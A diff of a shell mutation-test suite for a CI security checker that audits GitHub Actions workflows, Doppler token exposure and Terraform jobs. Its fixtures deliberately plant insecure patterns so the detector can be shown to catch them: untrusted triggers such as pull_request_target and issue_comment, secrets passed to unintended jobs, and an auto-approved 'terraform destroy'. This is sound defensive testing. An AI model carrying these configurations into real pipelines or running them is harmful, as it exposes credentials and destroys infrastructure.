+# 8e (security review): a caller on `pull_request_target`. The called job runs with the caller's
+# context (default-branch ref, so the main-only policy admits it) and G1f reads only its own
+# `workflow_call` trigger, so a head checkout there would pass every row if this caller were covered.
+MUTDIR="$(fixcopy g1-8e)"; assert_fixture_dir "$MUTDIR"
+if mutate g1-8e-reusable-caller-on-pull-request-target "$MUTDIR/tree/.github/workflows/tierb-reusable-caller.yml" 2 's/^on: workflow_dispatch$/on: [pull_request_target]/'; then
+  fixcensus "$MUTDIR" "$T/mut/g1-8e.tsv" ""
+  mutant_red g1-8e-reusable-caller-on-pull-request-target wf_row "$T/mut/g1-8e.tsv" "G1b:"
+fi
+# 8f (security review): a "caller" that also carries its own `steps:` is not a pure call, so its body
+# must not ride on the callee's environment.
+MUTDIR="$(fixcopy g1-8f)"; assert_fixture_dir "$MUTDIR"
+if mutate g1-8f-reusable-caller-with-steps "$MUTDIR/tree/.github/workflows/tierb-reusable-caller.yml" 2 '$a\    steps:\n      - run: echo x'; then
+  fixcensus "$MUTDIR" "$T/mut/g1-8f.tsv" ""
+  mutant_red g1-8f-reusable-caller-with-steps wf_row "$T/mut/g1-8f.tsv" "G1b:"
+fi
+# 8g (security review, round 2): one level of indirection. A pull_request_target workflow calls the
+# caller, which is now `workflow_call` and forwards the secret; every job runs in the TOP context.
+MUTDIR="$(fixcopy g1-8g)"; assert_fixture_dir "$MUTDIR"
+if mutate g1-8g-reusable-caller-is-itself-workflow-call "$MUTDIR/tree/.github/workflows/tierb-reusable-caller.yml" 2 's/^on: workflow_dispatch$/on: workflow_call/'; then
+  printf 'name: zz\non: pull_request_target\njobs:\n  top:\n    uses: ./.github/workflows/tierb-reusable-caller.yml\n' > "$MUTDIR/tree/.github/workflows/zz-top.yml"
+  fixcensus "$MUTDIR" "$T/mut/g1-8g.tsv" ""
+  mutant_red g1-8g-reusable-caller-is-itself-workflow-call wf_row "$T/mut/g1-8g.tsv" "G1b:"
+fi
+# 8h (security review, round 2): a `workflow_run` caller: default-branch context, and its head_sha
+# can name a fork PR's code.
+MUTDIR="$(fixcopy g1-8h)"; assert_fixture_dir "$MUTDIR"
+if mutate g1-8h-reusable-caller-on-workflow-run "$MUTDIR/tree/.github/workflows/tierb-reusable-caller.yml" 2 's/^on: workflow_dispatch$/on: workflow_run/'; then
+  fixcensus "$MUTDIR" "$T/mut/g1-8h.tsv" ""
+  mutant_red g1-8h-reusable-caller-on-workflow-run wf_row "$T/mut/g1-8h.tsv" "G1b:"
+fi
+# 8i (security review, round 3): `issue_comment` runs on the default-branch ref and anyone can comment
+# on a PR; no denylist named it, which is why the trigger check is an allowlist.
+MUTDIR="$(fixcopy g1-8i)"; assert_fixture_dir "$MUTDIR"
+if mutate g1-8i-reusable-caller-on-issue-comment "$MUTDIR/tree/.github/workflows/tierb-reusable-caller.yml" 2 's/^on: workflow_dispatch$/on: [workflow_dispatch, issue_comment]/'; then
+  fixcensus "$MUTDIR" "$T/mut/g1-8i.tsv" ""
+  mutant_red g1-8i-reusable-caller-on-issue-comment wf_row "$T/mut/g1-8i.tsv" "G1b:"
 fi
 # Row 9 (U5) — an environment OUTSIDE tier_b_environments: a name O3 never seeds, so GitHub
 # auto-creates it with no branch policy at all.
@@ -3664,6 +6287,39 @@ if mutate g2-2-second-run-no-flag "$MUTDIR/tree/.github/workflows/tierb-apply.ym
   fixcensus "$MUTDIR" "$T/mut/g2-2.tsv" ""
   mutant_red g2-2-second-run-no-flag wf_row "$T/mut/g2-2.tsv" "G2a:"
 fi
+# Row 2b (#12742 R3) — a SECOND `doppler run` behind a `timeout N` prefix, without the flag. CMD_POS must
+# read `timeout 90 doppler run` as a command, or every time-bounded leg escapes the census.
+MUTDIR="$(fixcopy g2-2b)"; assert_fixture_dir "$MUTDIR"
+if mutate g2-2b-timeout-prefixed-run-no-flag "$MUTDIR/tree/.github/workflows/tierb-apply.yml" 1 '/^          bash scripts\/tierb-helper\.sh$/a\          OUT="$(timeout 90 doppler run -p soleur -c prd_terraform -- terraform output -raw x)"'; then
+  fixcensus "$MUTDIR" "$T/mut/g2-2b.tsv" ""
+  mutant_red g2-2b-timeout-prefixed-run-no-flag wf_row "$T/mut/g2-2b.tsv" "G2a:"
+fi
+# Rows 2c-2g (#12742 round 2) — G2a fails closed on the PREFIX: a flagless `doppler run` behind any wrapper CMD_POS
+# does not list (timeout options, a unit-suffixed duration, `env -u`, a quoted command substitution) still reds.
+g2_prefix_row() { # <name> <the added run line>
+  MUTDIR="$(fixcopy "$1")"; assert_fixture_dir "$MUTDIR"
+  if mutate "$1" "$MUTDIR/tree/.github/workflows/tierb-apply.yml" 1 "/^          bash scripts\/tierb-helper\.sh\$/a\\          $2"; then
+    fixcensus "$MUTDIR" "$T/mut/$1.tsv" ""
+    mutant_red "$1" wf_row "$T/mut/$1.tsv" "G2a:"
+  fi
+}
+g2_prefix_row g2-2c-timeout-kill-after-no-flag 'timeout -k 5 90 doppler run -p soleur -c prd_terraform -- terraform output -raw x'
+g2_prefix_row g2-2d-timeout-preserve-status-no-flag 'timeout --preserve-status 90 doppler run -p soleur -c prd_terraform -- terraform output -raw x'
+g2_prefix_row g2-2e-timeout-1m30s-no-flag 'timeout 1m30s doppler run -p soleur -c prd_terraform -- terraform output -raw x'
+g2_prefix_row g2-2f-env-unset-no-flag 'env -u X doppler run -p soleur -c prd_terraform -- terraform output -raw x'
+g2_prefix_row g2-2g-quoted-substitution-no-flag 'OUT="$(timeout -k 5 90 doppler run -p soleur -c prd_terraform -- terraform output -raw x)"'
+# Row 2h (control, must stay GREEN): `doppler run` inside quoted operator prose (a message variable, a case-arm echo)
+# is data, so the fail-closed prefix rule neither reds G2a nor counts it as an invocation.
+MUTDIR="$(fixcopy g2-2h)"; assert_fixture_dir "$MUTDIR"
+if mutate g2-2h-quoted-prose-stays-data "$MUTDIR/tree/.github/workflows/tierb-apply.yml" 2 '/^          bash scripts\/tierb-helper\.sh$/a\          LEVER="route back: doppler run -p soleur -c prd_terraform -- terraform output -raw x"\n          case 1 in 5) echo "read '"'"'doppler run -p soleur -c prd -- y'"'"' first" ;; esac'; then
+  fixcensus "$MUTDIR" "$T/mut/g2-2h.tsv" ""
+  _g2n() { grep -oE '^ok	G2a: .*\[[0-9]+ invocations' "$1" | grep -oE '[0-9]+ invocations'; }
+  if [ -n "$(_g2n "$T/control.tsv")" ] && [ "$(_g2n "$T/mut/g2-2h.tsv")" = "$(_g2n "$T/control.tsv")" ]; then
+    pass "M-g2-2h-quoted-prose: quoted operator prose naming \`doppler run\` stays data (G2a green, invocation count unchanged)"
+  else
+    fail "M-g2-2h-quoted-prose: G2a read quoted prose as an invocation" "$(grep G2a "$T/mut/g2-2h.tsv" | cut -c1-240)"
+  fi
+fi
 # Row 3 — the flag removed from a `doppler run` inside the script a Tier-B job invokes by
 # `bash scripts/<x>.sh`. A census that skips script indirection stays green here.
 MUTDIR="$(fixcopy g2-3)"; assert_fixture_dir "$MUTDIR"
@@ -3780,6 +6436,14 @@ cp "$T/ipt.py" "$T/ipt-g4-12.py" || { printf 'FAIL SETUP: g4-12 checker copy\n' 
 if mutate g4-12-live-store-in-allowance "$T/ipt-g4-12.py" 1 's/^(        )("hcloud_server\.inngest_backstop_wipe": ".*)$/\1"hcloud_volume.inngest_redis_luks": "x",\n\1\2/'; then
   python3 "$T/ipt-g4-12.py" "$MUTDIR/tree/.github" "$MUTDIR/tree" "" "$MUTDIR/base" > "$T/mut/g4-12.tsv" 2> "$T/mut/g4-12.tsv.err"
   mutant_red g4-12-live-store-in-allowance wf_row "$T/mut/g4-12.tsv" "G4f:"
+fi
+# Row 15 — a PROTECTED address placed in INTENDED_DESTROYS trips G4f too (#12158, TDR-2): rows 10 and 12 drive only the
+# other dict. The edit is anchored on the dict's opening line, so it lands whatever entries the dict holds.
+MUTDIR="$(fixcopy g4-15)"; assert_fixture_dir "$MUTDIR"
+cp "$T/ipt.py" "$T/ipt-g4-15.py" || { printf 'FAIL SETUP: g4-15 checker copy\n' >&2; exit 1; }
+if mutate g4-15-protected-in-intended-destroys "$T/ipt-g4-15.py" 1 '/^INTENDED_DESTROYS = \{$/{n;s/$/\n        "doppler_project.inngest": "x",/}'; then
+  python3 "$T/ipt-g4-15.py" "$MUTDIR/tree/.github" "$MUTDIR/tree" "" "$MUTDIR/base" > "$T/mut/g4-15.tsv" 2> "$T/mut/g4-15.tsv.err"
+  mutant_red g4-15-protected-in-intended-destroys wf_row "$T/mut/g4-15.tsv" "G4f:"
 fi
 # Rows 13 and 14 — the two other spellings ANY_TARGET reads on a plan step: the space form `-target ADDR` and `-replace=ADDR`.
 # Row 9 drives only `-target=`; dropping either alternative from the regex left the suite green.
@@ -4368,6 +7032,1239 @@ if fixture_written g6q-fourth-opt-in "$MUTDIR/tree/.github/workflows/zz-g6q.yml"
   fixcensus "$MUTDIR" "$T/mut/g6q-extra.tsv" ""
   mutant_red g6q-fourth-opt-in wf_row "$T/mut/g6q-extra.tsv" "G6q:"
 fi
+# Row q (S2, #13199 P3) — an expression where `true` belongs: a literal-true-only walker missed it.
+MUTDIR="$(fixcopy g6q-expr)"; assert_fixture_dir "$MUTDIR"
+if mutate g6q-opt-in-expression "$MUTDIR/tree/.github/workflows/tierb-apply.yml" 2 "s/^          github-app-runtime-token: true\$/          github-app-runtime-token: \${{ github.event_name == 'push' }}/"; then
+  fixcensus "$MUTDIR" "$T/mut/g6q-expr.tsv" ""
+  mutant_red g6q-opt-in-expression wf_row "$T/mut/g6q-expr.tsv" "G6q:"
+fi
+# G8a (#13199 P3) — the R2 opt-in map: an opt-in dropped, the drift expression widened to `true`,
+# the drift matrix losing its web-root leg, and a third job opting in.
+MUTDIR="$(fixcopy g8a-drop)"; assert_fixture_dir "$MUTDIR"
+if mutate g8a-opt-in-dropped "$MUTDIR/tree/.github/workflows/tierb-apply.yml" 1 '/^          r2-account-tokens: true$/d'; then
+  fixcensus "$MUTDIR" "$T/mut/g8a-drop.tsv" ""
+  mutant_red g8a-opt-in-dropped wf_row "$T/mut/g8a-drop.tsv" "G8a:"
+fi
+MUTDIR="$(fixcopy g8a-widen)"; assert_fixture_dir "$MUTDIR"
+if mutate g8a-drift-expression-widened "$MUTDIR/tree/.github/workflows/tierb-drift.yml" 2 's/^          r2-account-tokens: \$\{\{ matrix\.directory == .apps\/web-platform\/infra. \}\}$/          r2-account-tokens: true/'; then
+  fixcensus "$MUTDIR" "$T/mut/g8a-widen.tsv" ""
+  mutant_red g8a-drift-expression-widened wf_row "$T/mut/g8a-widen.tsv" "G8a:"
+fi
+MUTDIR="$(fixcopy g8a-leg)"; assert_fixture_dir "$MUTDIR"
+if mutate g8a-matrix-web-leg-renamed "$MUTDIR/tree/.github/workflows/tierb-drift.yml" 2 's/^          - apps\/web-platform\/infra$/          - apps\/web-platform\/infra-renamed/'; then
+  fixcensus "$MUTDIR" "$T/mut/g8a-leg.tsv" ""
+  mutant_red g8a-matrix-web-leg-renamed wf_row "$T/mut/g8a-leg.tsv" "G8a:"
+fi
+MUTDIR="$(fixcopy g8a-extra)"; assert_fixture_dir "$MUTDIR"
+printf 'name: zz\non: workflow_dispatch\njobs:\n  extra:\n    runs-on: ubuntu-24.04\n    environment: infra-privileged\n    steps:\n      - uses: ./.github/actions/infra-credentials\n        with:\n          doppler-token-infra-privileged: ${{ secrets.DOPPLER_TOKEN_INFRA_PRIVILEGED }}\n          r2-account-tokens: true\n' > "$MUTDIR/tree/.github/workflows/zz-g8a.yml"
+if fixture_written g8a-third-opt-in "$MUTDIR/tree/.github/workflows/zz-g8a.yml"; then
+  fixcensus "$MUTDIR" "$T/mut/g8a-extra.tsv" ""
+  mutant_red g8a-third-opt-in wf_row "$T/mut/g8a-extra.tsv" "G8a:"
+fi
+# G8b (#13199 P3) — a second loader step in an opted-in job (it would re-export the stand-in over
+# the delivered value), and a composite that wraps the loader.
+MUTDIR="$(fixcopy g8b-second)"; assert_fixture_dir "$MUTDIR"
+if mutate g8b-second-loader-step "$MUTDIR/tree/.github/workflows/tierb-drift.yml" 1 "/^          r2-account-tokens: \\\$\\{\\{ matrix/a\\      - uses: ./.github/actions/infra-credentials"; then
+  fixcensus "$MUTDIR" "$T/mut/g8b-second.tsv" ""
+  mutant_red g8b-second-loader-step wf_row "$T/mut/g8b-second.tsv" "G8b:"
+fi
+MUTDIR="$(fixcopy g8b-wrap)"; assert_fixture_dir "$MUTDIR"
+mkdir -p "$MUTDIR/tree/.github/actions/zz-wrap"
+printf 'name: zz wrap\nruns:\n  using: composite\n  steps:\n    - uses: ./.github/actions/infra-credentials\n' > "$MUTDIR/tree/.github/actions/zz-wrap/action.yml"
+if fixture_written g8b-composite-wraps-loader "$MUTDIR/tree/.github/actions/zz-wrap/action.yml"; then
+  fixcensus "$MUTDIR" "$T/mut/g8b-wrap.tsv" ""
+  mutant_red g8b-composite-wraps-loader wf_row "$T/mut/g8b-wrap.tsv" "G8b:"
+fi
+# (#13199 P3 review) the loader-identity and raw-value holes: a YAML `yes`, a `..`-spelled loader, a
+# remote-pinned loader, a renamed copy taking the opt-in input, and a NESTED composite wrapper.
+MUTDIR="$(fixcopy g8a-yes)"; assert_fixture_dir "$MUTDIR"
+if mutate g8a-yaml-yes-value "$MUTDIR/tree/.github/workflows/tierb-apply.yml" 2 's/^          r2-account-tokens: true$/          r2-account-tokens: yes/'; then
+  fixcensus "$MUTDIR" "$T/mut/g8a-yes.tsv" ""
+  mutant_red g8a-yaml-yes-value wf_row "$T/mut/g8a-yes.tsv" "G8a:"
+fi
+MUTDIR="$(fixcopy g8b-dotdot)"; assert_fixture_dir "$MUTDIR"
+if mutate g8b-dotdot-loader-spelling "$MUTDIR/tree/.github/workflows/tierb-drift.yml" 2 's|^      - uses: \./\.github/actions/infra-credentials$|      - uses: ./.github/actions/../actions/infra-credentials|'; then
+  fixcensus "$MUTDIR" "$T/mut/g8b-dotdot.tsv" ""
+  mutant_red g8b-dotdot-loader-spelling wf_row "$T/mut/g8b-dotdot.tsv" "G8b:"
+fi
+MUTDIR="$(fixcopy g8b-remote)"; assert_fixture_dir "$MUTDIR"
+if mutate g8b-remote-pinned-loader "$MUTDIR/tree/.github/workflows/tierb-drift.yml" 2 's|^      - uses: \./\.github/actions/infra-credentials$|      - uses: jikig-ai/soleur/.github/actions/infra-credentials@0123456789abcdef0123456789abcdef01234567|'; then
+  fixcensus "$MUTDIR" "$T/mut/g8b-remote.tsv" ""
+  mutant_red g8b-remote-pinned-loader wf_row "$T/mut/g8b-remote.tsv" "G8b:"
+fi
+MUTDIR="$(fixcopy g8b-copy)"; assert_fixture_dir "$MUTDIR"
+if mutate g8b-renamed-copy-takes-opt-in "$MUTDIR/tree/.github/workflows/tierb-drift.yml" 2 's|^      - uses: \./\.github/actions/infra-credentials$|      - uses: ./.github/actions/infra-creds-copy|'; then
+  fixcensus "$MUTDIR" "$T/mut/g8b-copy.tsv" ""
+  mutant_red g8b-renamed-copy-takes-opt-in wf_row "$T/mut/g8b-copy.tsv" "G8b:"
+fi
+MUTDIR="$(fixcopy g8b-nested)"; assert_fixture_dir "$MUTDIR"
+mkdir -p "$MUTDIR/tree/.github/actions/zz/nested"
+printf 'name: zz nested\nruns:\n  using: composite\n  steps:\n    - uses: ./.github/actions/../actions/infra-credentials\n' > "$MUTDIR/tree/.github/actions/zz/nested/action.yml"
+if fixture_written g8b-nested-composite-wraps-loader "$MUTDIR/tree/.github/actions/zz/nested/action.yml"; then
+  fixcensus "$MUTDIR" "$T/mut/g8b-nested.tsv" ""
+  mutant_red g8b-nested-composite-wraps-loader wf_row "$T/mut/g8b-nested.tsv" "G8b:"
+fi
+# ── G8c / G8d (G8f) / G8e / G8g (#13626, #13623-B) ──────────────────────────────────
+# G8c -- the doppler-token-tf map: an opt-in dropped (row 11: the fixture's DTF_MUST_NEED job, so G8d reds
+# too), an opt-in on a not-needs job (row 5: G8c AND G8d, so the derivation cannot be "everything needs"),
+# the drift expression widened to `true` (every non-doppler leg would receive the token), and a YAML `yes`.
+MUTDIR="$(fixcopy g8c-drop)"; assert_fixture_dir "$MUTDIR"
+if mutate g8c-opt-in-dropped "$MUTDIR/tree/.github/workflows/tierb-apply.yml" 1 '/^          doppler-token-tf: true$/d'; then
+  fixcensus "$MUTDIR" "$T/mut/g8c-drop.tsv" ""
+  mutant_red g8c-opt-in-dropped wf_row "$T/mut/g8c-drop.tsv" "G8c:"
+  mutant_red g8d-pinned-job-opt-in-dropped wf_row "$T/mut/g8c-drop.tsv" "G8d:"
+fi
+MUTDIR="$(fixcopy g8c-extra)"; assert_fixture_dir "$MUTDIR"
+if mutate g8c-not-needs-job-opts-in "$MUTDIR/tree/.github/workflows/tierb-reusable-called.yml" 1 '/^          doppler-token-infra-privileged:/a\          doppler-token-tf: true'; then
+  fixcensus "$MUTDIR" "$T/mut/g8c-extra.tsv" ""
+  mutant_red g8c-not-needs-job-opts-in wf_row "$T/mut/g8c-extra.tsv" "G8c:"
+  mutant_red g8d-not-needs-job-opts-in wf_row "$T/mut/g8c-extra.tsv" "G8d:"
+fi
+MUTDIR="$(fixcopy g8c-widen)"; assert_fixture_dir "$MUTDIR"
+if mutate g8c-drift-expression-widened "$MUTDIR/tree/.github/workflows/tierb-drift.yml" 2 's/^          doppler-token-tf: \$\{\{ matrix\.directory == .apps\/web-platform\/infra. \}\}$/          doppler-token-tf: true/'; then
+  fixcensus "$MUTDIR" "$T/mut/g8c-widen.tsv" ""
+  mutant_red g8c-drift-expression-widened wf_row "$T/mut/g8c-widen.tsv" "G8c:"
+  mutant_red g8d-drift-non-doppler-legs-opted-in wf_row "$T/mut/g8c-widen.tsv" "G8d:"
+fi
+MUTDIR="$(fixcopy g8c-yes)"; assert_fixture_dir "$MUTDIR"
+if mutate g8c-yaml-yes-value "$MUTDIR/tree/.github/workflows/tierb-apply.yml" 2 's/^          doppler-token-tf: true$/          doppler-token-tf: yes/'; then
+  fixcensus "$MUTDIR" "$T/mut/g8c-yes.tsv" ""
+  mutant_red g8c-yaml-yes-value wf_row "$T/mut/g8c-yes.tsv" "G8c:"
+fi
+# G8d -- the derivation. G8f, THE UNSEEN-INSTANCE MUTANT: a brand-new job that applies the doppler root with no
+# opt-in (written first: the row exists to catch the job nobody listed).
+MUTDIR="$(fixcopy g8f-unseen)"; assert_fixture_dir "$MUTDIR"
+printf 'name: zz\non: workflow_dispatch\njobs:\n  unseen:\n    runs-on: ubuntu-24.04\n    environment: infra-privileged\n    steps:\n      - uses: ./.github/actions/infra-credentials\n        with:\n          doppler-token-infra-privileged: ${{ secrets.DOPPLER_TOKEN_INFRA_PRIVILEGED }}\n      - working-directory: apps/web-platform/infra\n        run: terraform apply -input=false -auto-approve\n' > "$MUTDIR/tree/.github/workflows/zz-g8f.yml"
+if fixture_written g8f-unseen-instance "$MUTDIR/tree/.github/workflows/zz-g8f.yml"; then
+  fixcensus "$MUTDIR" "$T/mut/g8f-unseen.tsv" ""
+  mutant_red g8f-unseen-instance wf_row "$T/mut/g8f-unseen.tsv" "G8d:"
+fi
+# Row 2 -- a SECOND needs job in a file whose first job is compliant (the walk must not stop at a member).
+MUTDIR="$(fixcopy g8d-second)"; assert_fixture_dir "$MUTDIR"
+if mutate g8d-second-member "$MUTDIR/tree/.github/workflows/tierb-apply.yml" 9 '$a\  apply_second:\n    runs-on: ubuntu-24.04\n    environment: infra-privileged\n    steps:\n      - uses: ./.github/actions/infra-credentials\n        with:\n          doppler-token-infra-privileged: ${{ secrets.DOPPLER_TOKEN_INFRA_PRIVILEGED }}\n      - working-directory: ${{ env.INFRA_DIR }}\n        run: terraform destroy -input=false -auto-approve'; then
+  fixcensus "$MUTDIR" "$T/mut/g8d-second.tsv" ""
+  mutant_red g8d-second-member wf_row "$T/mut/g8d-second.tsv" "G8d:"
+fi
+# Row 3 -- the read is two hops away: the job's script SOURCES a scripts/lib helper that reads the token.
+MUTDIR="$(fixcopy g8d-src)"; assert_fixture_dir "$MUTDIR"
+printf 'name: zz\non: workflow_dispatch\njobs:\n  src:\n    runs-on: ubuntu-24.04\n    environment: infra-privileged\n    steps:\n      - uses: ./.github/actions/infra-credentials\n        with:\n          doppler-token-infra-privileged: ${{ secrets.DOPPLER_TOKEN_INFRA_PRIVILEGED }}\n      - run: bash "${GITHUB_WORKSPACE}/scripts/zz-caller.sh"\n' > "$MUTDIR/tree/.github/workflows/zz-g8d-src.yml"
+printf '#!/usr/bin/env bash\nset -euo pipefail\nsource "$(dirname "$0")/lib/zz-token.sh"\nzz_token\n' > "$MUTDIR/tree/scripts/zz-caller.sh"
+printf '#!/usr/bin/env bash\nzz_token() { printf %%s "${DOPPLER_TOKEN_TF:?}" > /dev/null; }\n' > "$MUTDIR/tree/scripts/lib/zz-token.sh"
+if fixture_written g8d-sourced-helper-reads-token "$MUTDIR/tree/scripts/lib/zz-token.sh"; then
+  fixcensus "$MUTDIR" "$T/mut/g8d-src.tsv" ""
+  mutant_red g8d-sourced-helper-reads-token wf_row "$T/mut/g8d-src.tsv" "G8d:"
+fi
+# Row 4 -- a terraform apply whose directory cannot be resolved is UNCLASSIFIED, and reds for that reason.
+MUTDIR="$(fixcopy g8d-uncl)"; assert_fixture_dir "$MUTDIR"
+printf 'name: zz\non: workflow_dispatch\njobs:\n  uncl:\n    runs-on: ubuntu-24.04\n    environment: infra-privileged\n    steps:\n      - uses: ./.github/actions/infra-credentials\n        with:\n          doppler-token-infra-privileged: ${{ secrets.DOPPLER_TOKEN_INFRA_PRIVILEGED }}\n      - run: terraform -chdir="$NOWHERE_DIR" apply -input=false -auto-approve\n' > "$MUTDIR/tree/.github/workflows/zz-g8d-uncl.yml"
+if fixture_written g8d-unresolvable-directory "$MUTDIR/tree/.github/workflows/zz-g8d-uncl.yml"; then
+  fixcensus "$MUTDIR" "$T/mut/g8d-uncl.tsv" ""
+  mutant_red g8d-unresolvable-directory wf_row "$T/mut/g8d-uncl.tsv" "G8d:"
+  if grep -qF 'unclassified=' < <(grep -F 'G8d:' "$T/mut/g8d-uncl.tsv"); then
+    pass "M-g8d-unresolvable-directory: G8d names the job UNCLASSIFIED (the cause), not merely red"
+  else
+    fail "M-g8d-unresolvable-directory: G8d did not name the unresolvable directory as unclassified" "$(grep -F 'G8d:' "$T/mut/g8d-uncl.tsv" | cut -c1-240)"
+  fi
+fi
+# Row 6 -- dispatch: an empty workflow tree scans zero broad loader jobs, and G8d (and G8e's empty reference
+# scan) red on their population floors, not vacuously green.
+mutant_red g8d-empty-population wf_row "$T/empty-gh.tsv" "G8d:"
+mutant_red g8e-empty-reference-scan wf_row "$T/empty-gh.tsv" "G8e:"
+# Row 7 -- the root's provider line is gone: the root-discovery floor (and the derivation) reds.
+MUTDIR="$(fixcopy g8d-root)"; assert_fixture_dir "$MUTDIR"
+if mutate g8d-root-provider-line-dropped "$MUTDIR/tree/apps/web-platform/infra/providers.tf" 1 '/doppler_token = var\.doppler_token_tf/d'; then
+  fixcensus "$MUTDIR" "$T/mut/g8d-root.tsv" ""
+  mutant_red g8d-root-provider-line-dropped wf_row "$T/mut/g8d-root.tsv" "G8d:"
+fi
+# Row 8 -- an invoked script applies the doppler root without naming the token (user-impact F1).
+MUTDIR="$(fixcopy g8d-sh-apply)"; assert_fixture_dir "$MUTDIR"
+printf 'name: zz\non: workflow_dispatch\njobs:\n  shapply:\n    runs-on: ubuntu-24.04\n    environment: infra-privileged\n    steps:\n      - uses: ./.github/actions/infra-credentials\n        with:\n          doppler-token-infra-privileged: ${{ secrets.DOPPLER_TOKEN_INFRA_PRIVILEGED }}\n      - run: bash scripts/zz-apply.sh\n' > "$MUTDIR/tree/.github/workflows/zz-g8d-shapply.yml"
+printf '#!/usr/bin/env bash\nset -euo pipefail\nterraform -chdir=apps/web-platform/infra apply -input=false -auto-approve\n' > "$MUTDIR/tree/scripts/zz-apply.sh"
+if fixture_written g8d-script-applies-root "$MUTDIR/tree/scripts/zz-apply.sh"; then
+  fixcensus "$MUTDIR" "$T/mut/g8d-sh-apply.tsv" ""
+  mutant_red g8d-script-applies-root wf_row "$T/mut/g8d-sh-apply.tsv" "G8d:"
+fi
+# Row 9 -- an invoked script calls the operator lever `doppler-read.sh tfapply` (it pins the web root).
+MUTDIR="$(fixcopy g8d-sh-dread)"; assert_fixture_dir "$MUTDIR"
+printf 'name: zz\non: workflow_dispatch\njobs:\n  shdread:\n    runs-on: ubuntu-24.04\n    environment: infra-privileged\n    steps:\n      - uses: ./.github/actions/infra-credentials\n        with:\n          doppler-token-infra-privileged: ${{ secrets.DOPPLER_TOKEN_INFRA_PRIVILEGED }}\n      - run: bash scripts/zz-dread.sh\n' > "$MUTDIR/tree/.github/workflows/zz-g8d-shdread.yml"
+printf '#!/usr/bin/env bash\nset -euo pipefail\nbash scripts/lib/doppler-read.sh tfapply apply -input=false -auto-approve\n' > "$MUTDIR/tree/scripts/zz-dread.sh"
+if fixture_written g8d-script-calls-tfapply "$MUTDIR/tree/scripts/zz-dread.sh"; then
+  fixcensus "$MUTDIR" "$T/mut/g8d-sh-dread.tsv" ""
+  mutant_red g8d-script-calls-tfapply wf_row "$T/mut/g8d-sh-dread.tsv" "G8d:"
+fi
+# G8e -- the R2 read token: a third job names it, a step env: carries it, the bracket form in a run body, the drift
+# job passes the bare secret, a job names it with no r2-account-tokens opt-in (the g8a-drop tree), a file outside
+# workflows/ names it, and a Tier-A job names it (ENV_SECRETS -> G1b).
+MUTDIR="$(fixcopy g8e-extra)"; assert_fixture_dir "$MUTDIR"
+printf 'name: zz\non: workflow_dispatch\njobs:\n  extra:\n    runs-on: ubuntu-24.04\n    environment: infra-privileged\n    steps:\n      - uses: ./.github/actions/infra-credentials\n        with:\n          doppler-token-infra-privileged: ${{ secrets.DOPPLER_TOKEN_INFRA_PRIVILEGED }}\n          doppler-token-r2-account-tokens: ${{ secrets.DOPPLER_TOKEN_R2_ACCOUNT_TOKENS }}\n' > "$MUTDIR/tree/.github/workflows/zz-g8e.yml"
+if fixture_written g8e-third-job-names-token "$MUTDIR/tree/.github/workflows/zz-g8e.yml"; then
+  fixcensus "$MUTDIR" "$T/mut/g8e-extra.tsv" ""
+  mutant_red g8e-third-job-names-token wf_row "$T/mut/g8e-extra.tsv" "G8e:"
+fi
+MUTDIR="$(fixcopy g8e-env)"; assert_fixture_dir "$MUTDIR"
+if mutate g8e-token-in-step-env "$MUTDIR/tree/.github/workflows/tierb-apply.yml" 2 '/^      - name: Extract backend credentials$/a\        env:\n          R2T: ${{ secrets.DOPPLER_TOKEN_R2_ACCOUNT_TOKENS }}'; then
+  fixcensus "$MUTDIR" "$T/mut/g8e-env.tsv" ""
+  mutant_red g8e-token-in-step-env wf_row "$T/mut/g8e-env.tsv" "G8e:"
+fi
+MUTDIR="$(fixcopy g8e-bracket)"; assert_fixture_dir "$MUTDIR"
+if mutate g8e-bracket-form-in-run "$MUTDIR/tree/.github/workflows/tierb-apply.yml" 1 "\$a\\          test -n \"\${{ secrets['DOPPLER_TOKEN_R2_ACCOUNT_TOKENS'] }}\""; then
+  fixcensus "$MUTDIR" "$T/mut/g8e-bracket.tsv" ""
+  mutant_red g8e-bracket-form-in-run wf_row "$T/mut/g8e-bracket.tsv" "G8e:"
+fi
+MUTDIR="$(fixcopy g8e-bare)"; assert_fixture_dir "$MUTDIR"
+if mutate g8e-drift-passes-bare-secret "$MUTDIR/tree/.github/workflows/tierb-drift.yml" 2 's/^          doppler-token-r2-account-tokens: .*$/          doppler-token-r2-account-tokens: ${{ secrets.DOPPLER_TOKEN_R2_ACCOUNT_TOKENS }}/'; then
+  fixcensus "$MUTDIR" "$T/mut/g8e-bare.tsv" ""
+  mutant_red g8e-drift-passes-bare-secret wf_row "$T/mut/g8e-bare.tsv" "G8e:"
+fi
+mutant_red g8e-token-without-r2-opt-in wf_row "$T/mut/g8a-drop.tsv" "G8e:"
+MUTDIR="$(fixcopy g8e-outside)"; assert_fixture_dir "$MUTDIR"
+printf '#!/usr/bin/env bash\nprintf %%s "${DOPPLER_TOKEN_R2_ACCOUNT_TOKENS:-}" > /dev/null\n' > "$MUTDIR/tree/scripts/zz-r2t.sh"
+if fixture_written g8e-named-outside-workflows "$MUTDIR/tree/scripts/zz-r2t.sh"; then
+  fixcensus "$MUTDIR" "$T/mut/g8e-outside.tsv" ""
+  mutant_red g8e-named-outside-workflows wf_row "$T/mut/g8e-outside.tsv" "G8e:"
+fi
+MUTDIR="$(fixcopy g8e-tiera)"; assert_fixture_dir "$MUTDIR"
+if mutate g8e-token-secret-in-a-tier-a-job "$MUTDIR/tree/.github/workflows/tiera.yml" 1 '$a\          T: ${{ secrets.DOPPLER_TOKEN_R2_ACCOUNT_TOKENS }}'; then
+  fixcensus "$MUTDIR" "$T/mut/g8e-tiera.tsv" ""
+  mutant_red g8e-token-secret-in-a-tier-a-job wf_row "$T/mut/g8e-tiera.tsv" "G1b:"
+fi
+# G8g -- a reader loses its stand-in refusal: inline (row 10), and inside the shared helper it sources.
+MUTDIR="$(fixcopy g8g-inline)"; assert_fixture_dir "$MUTDIR"
+if mutate g8g-inline-refusal-dropped "$MUTDIR/tree/scripts/dtf-reader.sh" 2 's/dp\.pt\.tierAplaceholderNotARealToken0000000000//'; then
+  fixcensus "$MUTDIR" "$T/mut/g8g-inline.tsv" ""
+  mutant_red g8g-inline-refusal-dropped wf_row "$T/mut/g8g-inline.tsv" "G8g:"
+fi
+MUTDIR="$(fixcopy g8g-helper)"; assert_fixture_dir "$MUTDIR"
+if mutate g8g-helper-refusal-dropped "$MUTDIR/tree/scripts/lib/dtf-refusal.sh" 2 's/dp\.pt\.tierAplaceholderNotARealToken0000000000//'; then
+  fixcensus "$MUTDIR" "$T/mut/g8g-helper.tsv" ""
